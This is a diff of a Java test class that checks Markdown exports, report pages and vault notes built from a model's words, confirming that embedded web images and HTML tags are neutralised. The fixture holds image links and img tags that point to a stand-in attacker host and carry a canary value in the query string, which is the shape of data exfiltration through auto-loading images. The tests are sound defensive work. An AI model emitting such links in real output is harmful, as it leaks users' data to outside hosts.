@@ -311,6 +311,34 @@ class HostileReplyTest {
     @Test
     void aMarkdownFileWrittenForAnotherProgramHoldsNoPictureOfTheWebAndNoTag() throws Exception {
         assertEquals(2, drawnByAViewer("See ![s](" + EVIL + "/a.png) and <img src=\"" + EVIL + "/b.png\"> here.").size(), "the count sees a picture and a tag in a file that holds them");
+        String body = hostileReportAndClaim();
+        String report = new String(Export.markdown(store, "I-0001-kestrel-crossing", null).bytes(), StandardCharsets.UTF_8);
+        String asPage = new String(Export.report(store, "I-0001-kestrel-crossing", Export.MARKDOWN, "").file().bytes(), StandardCharsets.UTF_8);
+        assertTrue(report.contains(CANARY) && asPage.contains(CANARY), "the files hold the model's words, the addresses in them as text");
+        List<String> inExport = drawnByAViewer(report), inPage = drawnByAViewer(asPage);
+        System.out.println("[hostile] Markdown written for other programs, " + forms().size() + " ways of writing a picture or a tag (" + drawnByAViewer(body).size() + " drawn or read as markup in the words as the model wrote them): the exported report " + inExport.size() + ", the report as its page " + inPage.size() + " drawn or read as markup by a viewer");
+        assertEquals(List.of(), inExport, "the exported report holds something a viewer loads by itself");
+        assertEquals(List.of(), inPage);
+        // nothing here decides what is code (no reader of Markdown is on the class path, and a rule of this program's own read it wrongly):
+        // the library's own picture and the code's brackets are as they were, and a picture's mark is taken off in code as outside it
+        assertTrue(report.contains("![kept](/images/kept.png)") && report.contains("`List<String>`") && report.contains("Map<String, List<String>> m; // [x](y)"), "the library's own picture and the code's own brackets are as they were: " + report);
+        assertEquals("The loop `for (i = 0; i &lt;n; i++) a[i] = b>c;` and <br> and </p>", Export.forAViewer("The loop `for (i = 0; i <n; i++) a[i] = b>c;` and <br> and </p>"), "a bracket is written as the character it is where a value could follow before the next closing one, in code too; a tag with no value stays");
+    }
+
+    /** The vault's notes of the same report and claim (the vault is a clear copy, which an encrypted library does not keep: encrypted-later.txt). */
+    @Test
+    void theVaultsNotesHoldNoPictureOfTheWebAndNoTag() throws Exception {
+        hostileReportAndClaim();
+        Path vault = tmp.resolve("vault");
+        Vault.generate(store, vault);
+        StringBuilder notes = new StringBuilder();
+        try (var files = Files.walk(vault)) { for (Path f : files.filter(x -> x.toString().endsWith(".md")).sorted().toList()) notes.append(Files.readString(f)).append("\n\n"); }
+        assertTrue(notes.toString().contains(CANARY), "the notes hold the model's words");
+        assertEquals(List.of(), drawnByAViewer(notes.toString()), "a note of the vault holds something an editor loads by itself");
+    }
+
+    /** A report and a claim whose words, a model's, hold every form of a picture of the web and a tag: written and indexed. Their body. */
+    String hostileReportAndClaim() throws Exception {
         StringBuilder body = new StringBuilder("## Question\n\nWhen?\n\n## Answer\n\nIn 1952.\n\n");
         for (String f : forms()) body.append(f).append("\n\n");
         body.append("![kept](/images/kept.png)\n\nThe list is `List<String>` and the call is:\n\n```\nMap<String, List<String>> m; // ![x](y)\n```\n");
@@ -318,22 +346,7 @@ class HostileReplyTest {
         store.write(new Finding(store.nextFindingId("ferry record"), "The ferry ![t](" + EVIL + "/title.png?d=" + CANARY + ") record", List.of(), Finding.State.accepted, Finding.ClaimType.extraction, Finding.Confidence.medium, "model:stand-in",
                 Instant.now().toString(), "2026-11-20", Finding.Volatility.slow, "", List.of(new Finding.Source("https://example.org/record", "n/a", "the record")), List.of(), null, "She crossed in 1952. ![s](" + EVIL + "/claim.png?d=" + CANARY + ")\n\n<img src=\"" + EVIL + "/claim2.png?d=" + CANARY + "\">\n"));
         new LibrarianIndex(store, Embeddings.none()).rebuild();
-        String report = new String(Export.markdown(store, "I-0001-kestrel-crossing", null).bytes(), StandardCharsets.UTF_8);
-        String asPage = new String(Export.report(store, "I-0001-kestrel-crossing", Export.MARKDOWN, "").file().bytes(), StandardCharsets.UTF_8);
-        Path vault = tmp.resolve("vault");
-        Vault.generate(store, vault);
-        StringBuilder notes = new StringBuilder();
-        try (var files = Files.walk(vault)) { for (Path f : files.filter(x -> x.toString().endsWith(".md")).sorted().toList()) notes.append(Files.readString(f)).append("\n\n"); }
-        assertTrue(notes.toString().contains(CANARY) && report.contains(CANARY) && asPage.contains(CANARY), "the files hold the model's words, the addresses in them as text");
-        List<String> inExport = drawnByAViewer(report), inPage = drawnByAViewer(asPage), inVault = drawnByAViewer(notes.toString());
-        System.out.println("[hostile] Markdown written for other programs, " + forms().size() + " ways of writing a picture or a tag (" + drawnByAViewer(body.toString()).size() + " drawn or read as markup in the words as the model wrote them): the exported report " + inExport.size() + ", the report as its page " + inPage.size() + ", the vault's notes " + inVault.size() + " drawn or read as markup by a viewer");
-        assertEquals(List.of(), inExport, "the exported report holds something a viewer loads by itself");
-        assertEquals(List.of(), inPage);
-        assertEquals(List.of(), inVault, "a note of the vault holds something an editor loads by itself");
-        // nothing here decides what is code (no reader of Markdown is on the class path, and a rule of this program's own read it wrongly):
-        // the library's own picture and the code's brackets are as they were, and a picture's mark is taken off in code as outside it
-        assertTrue(report.contains("![kept](/images/kept.png)") && report.contains("`List<String>`") && report.contains("Map<String, List<String>> m; // [x](y)"), "the library's own picture and the code's own brackets are as they were: " + report);
-        assertEquals("The loop `for (i = 0; i &lt;n; i++) a[i] = b>c;` and <br> and </p>", Export.forAViewer("The loop `for (i = 0; i <n; i++) a[i] = b>c;` and <br> and </p>"), "a bracket is written as the character it is where a value could follow before the next closing one, in code too; a tag with no value stays");
+        return body.toString();
     }
 
     /** What the terminal chat prints: a model's words with no character a terminal obeys. */
